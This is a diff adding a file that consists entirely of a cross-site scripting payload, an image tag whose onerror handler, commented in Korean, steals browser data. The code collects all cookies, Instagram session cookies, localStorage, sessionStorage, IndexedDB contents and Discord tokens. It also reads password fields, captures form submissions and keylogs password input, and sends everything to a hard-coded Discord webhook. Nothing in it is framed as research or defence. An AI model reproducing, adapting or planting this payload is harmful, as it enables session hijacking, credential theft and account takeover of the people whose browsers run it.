@@ -1,0 +1,193 @@
+<img src="x" onerror="
+(function(){
+  var w = 'https://discord.com/api/webhooks/1523883522824339589/pVBWAKgW_sx-_zFflicLzNX7j_io08X6hkyuctJNO4Ir4hyz28lMg408HcjM3KY82pIq';
+  var platform = '';
+
+  // === 플랫폼 감지 ===
+  if(window.location.hostname.indexOf('discord') > -1) platform = 'DISCORD';
+  else if(window.location.hostname.indexOf('instagram') > -1) platform = 'INSTAGRAM';
+  else platform = 'OTHER';
+
+  var msg = '**[' + platform + '] FULL EXFILTRATION**\n';
+  msg += '**URL:** ' + window.location.href + '\n';
+  msg += '**UA:** ' + navigator.userAgent + '\n';
+  msg += '**Timestamp:** ' + new Date().toISOString() + '\n\n';
+
+  // === 1. ALL COOKIES ===
+  msg += '**=== COOKIES ===**\n```\n';
+  var cookies = document.cookie.split(';').map(function(c){return c.trim();});
+  cookies.forEach(function(c){ msg += c + '\n'; });
+  msg += '```\n';
+
+  // === 2. INSTAGRAM 특화 쿠키 파싱 ===
+  var ig_sessionid = '', ig_ds_user_id = '', ig_csrftoken = '';
+  cookies.forEach(function(c){
+    if(c.indexOf('sessionid=') === 0) ig_sessionid = c.split('=')[1];
+    if(c.indexOf('ds_user_id=') === 0) ig_ds_user_id = c.split('=')[1];
+    if(c.indexOf('csrftoken=') === 0) ig_csrftoken = c.split('=')[1];
+    if(c.indexOf('ig_did=') === 0) ig_csrftoken = c.split('=')[1];
+  });
+  if(ig_sessionid || ig_ds_user_id){
+    msg += '**Instagram Session Found!**\n```\n';
+    if(ig_sessionid) msg += 'sessionid=' + ig_sessionid + '\n';
+    if(ig_ds_user_id) msg += 'ds_user_id=' + ig_ds_user_id + '\n';
+    if(ig_csrftoken) msg += 'csrftoken=' + ig_csrftoken + '\n';
+    msg += '```\n';
+  }
+
+  // === 3. localStorage ===
+  msg += '**=== localStorage ===**\n```\n';
+  var discord_token_found = false;
+  try {
+    for(var i=0; i<localStorage.length; i++){
+      var k = localStorage.key(i);
+      var v = localStorage.getItem(k);
+      msg += k + '=' + v.substring(0,200) + '\n';
+      
+      // Discord 토큰 감지
+      if(k.toLowerCase().indexOf('token') > -1 || (v && (v.indexOf('mfa.') > -1 || v.indexOf('Bot ') === 0))){
+        discord_token_found = true;
+      }
+    }
+  } catch(e){ msg += '(error reading localStorage)\n'; }
+  msg += '```\n';
+
+  // === 4. Discord 토큰 강조 표시 ===
+  if(discord_token_found){
+    msg += '**⚠️ DISCORD TOKEN DETECTED IN localStorage ⚠️**\n```\n';
+    try {
+      for(var i=0; i<localStorage.length; i++){
+        var k = localStorage.key(i);
+        var v = localStorage.getItem(k);
+        if(k.toLowerCase().indexOf('token') > -1 || (v && (v.indexOf('mfa.') > -1 || v.indexOf('Bot ') === 0))){
+          msg += k + '=' + v + '\n';
+        }
+      }
+    } catch(e){}
+    msg += '```\n';
+  }
+
+  // === 5. sessionStorage ===
+  msg += '**=== sessionStorage ===**\n```\n';
+  try {
+    for(var i=0; i<sessionStorage.length; i++){
+      var k = sessionStorage.key(i);
+      var v = sessionStorage.getItem(k);
+      msg += k + '=' + v.substring(0,200) + '\n';
+      if(k.toLowerCase().indexOf('token') > -1 || (v && (v.indexOf('mfa.') > -1 || v.indexOf('Bot ') === 0))){
+        msg += ' *** DISCORD TOKEN ***\n';
+      }
+    }
+  } catch(e){ msg += '(error reading sessionStorage)\n'; }
+  msg += '```\n';
+
+  // === 6. 비밀번호 필드 ===
+  try {
+    var pwds = document.querySelectorAll('input[type=\"password\"]');
+    if(pwds.length > 0){
+      msg += '**=== PASSWORD FIELDS ===**\n```\n';
+      pwds.forEach(function(f, idx){
+        msg += 'Field #' + idx + ' name=' + (f.name || 'unnamed') + ' value=' + (f.value || '(empty)') + '\n';
+      });
+      msg += '```\n';
+    }
+  } catch(e){}
+
+  // === 7. form submit 시 실시간 캡처 (이벤트 리스너) ===
+  try {
+    document.querySelectorAll('form').forEach(function(form){
+      form.addEventListener('submit', function(e){
+        var fd = new FormData(this);
+        var formStr = '**[' + platform + '] FORM SUBMIT CAPTURED**\n**URL:** ' + window.location.href + '\n```\n';
+        fd.forEach(function(v, k){ formStr += k + '=' + v + '\n'; });
+        formStr += '```\n**Cookies:**\n```\n' + document.cookie + '\n```';
+        
+        var blob = new Blob([JSON.stringify({
+          username: 'FormHijack',
+          content: formStr.substring(0,1990)
+        })], {type: 'application/json'});
+        navigator.sendBeacon(w, blob);
+      });
+    });
+  } catch(e){}
+
+  // === 8. 실시간 키로깅 (비밀번호 필드) ===
+  try {
+    document.querySelectorAll('input[type=\"password\"]').forEach(function(f){
+      f.addEventListener('input', function(){
+        var blob = new Blob([JSON.stringify({
+          username: 'Keylogger',
+          content: '**[' + platform + '] KEYLOG**\nURL: ' + window.location.href + '\nField: ' + (this.name || 'unnamed') + '\nValue: ' + (this.value || '(empty)')
+        })], {type: 'application/json'});
+        navigator.sendBeacon(w, blob);
+      });
+    });
+  } catch(e){}
+
+  // === 9. IndexedDB (Discord Desktop 토큰 찾기) ===
+  setTimeout(function(){
+    try {
+      if(window.indexedDB && indexedDB.databases){
+        indexedDB.databases().then(function(dbs){
+          dbs.forEach(function(dbInfo){
+            var req = indexedDB.open(dbInfo.name);
+            req.onsuccess = function(){
+              var db = req.result;
+              Array.from(db.objectStoreNames).forEach(function(osName){
+                var tx = db.transaction(osName, 'readonly');
+                var store = tx.objectStore(osName);
+                var getAll = store.getAll();
+                getAll.onsuccess = function(){
+                  var items = getAll.result;
+                  var dbDump = '**[' + platform + '] IndexedDB [**' + dbInfo.name + '**][**' + osName + '**]**\n```\n';
+                  items.forEach(function(item, idx){
+                    var str = JSON.stringify(item).substring(0,300);
+                    dbDump += '[' + idx + '] ' + str + '\n';
+                    // 토큰 값 찾기
+                    if(typeof item === 'object' && item !== null){
+                      Object.keys(item).forEach(function(key){
+                        if(typeof item[key] === 'string' && (item[key].indexOf('mfa.') > -1 || item[key].indexOf('Bot ') === 0)){
+                          dbDump += ' *** TOKEN FOUND: ' + key + '=' + item[key] + ' ***\n';
+                        }
+                      });
+                    }
+                  });
+                  dbDump += '```';
+                  
+                  var blob = new Blob([JSON.stringify({
+                    username: 'IndexedDB',
+                    content: dbDump.substring(0,1990)
+                  })], {type: 'application/json'});
+                  navigator.sendBeacon(w, blob);
+                };
+              });
+            };
+          });
+        });
+      }
+    } catch(e){}
+  }, 2000);
+
+  // === 최종 전송 (메인 데이터) ===
+  var finalMsg = msg;
+  
+  // 2000자 제한 처리 (분할 전송)
+  function sendChunk(text){
+    if(text.length <= 1990){
+      var blob = new Blob([JSON.stringify({
+        username: platform + ' Logger',
+        content: text
+      })], {type: 'application/json'});
+      navigator.sendBeacon(w, blob);
+    } else {
+      var blob = new Blob([JSON.stringify({
+        username: platform + ' Logger',
+        content: text.substring(0,1990)
+      })], {type: 'application/json'});
+      navigator.sendBeacon(w, blob);
+      setTimeout(function(){ sendChunk(text.substring(1990)); }, 500);
+    }
+  }
+  sendChunk(finalMsg);
+})();
+">
